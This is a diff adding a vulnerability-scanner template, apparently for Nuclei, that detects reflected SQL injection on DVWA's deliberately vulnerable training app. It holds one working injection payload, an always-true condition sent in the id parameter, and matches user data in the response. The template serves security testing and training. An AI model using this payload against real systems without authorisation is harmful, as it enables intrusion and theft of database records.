@@ -1,0 +1,29 @@
+id: dvwa-sqli-low
+
+info:
+  name: DVWA SQL Injection (Low)
+  author: brendan
+  severity: high
+  description: >
+    Detects the reflected SQL injection on DVWA's low-security SQLi page
+    by submitting a classic always-true payload and matching the user
+    data returned in the response.
+  tags: sqli,dvwa
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/vulnerabilities/sqli/?id=1'+OR+'1'%3D'1&Submit=Submit"
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "First name"
+          - "Surname"
+        condition: and
+
+      - type: status
+        status:
+          - 200
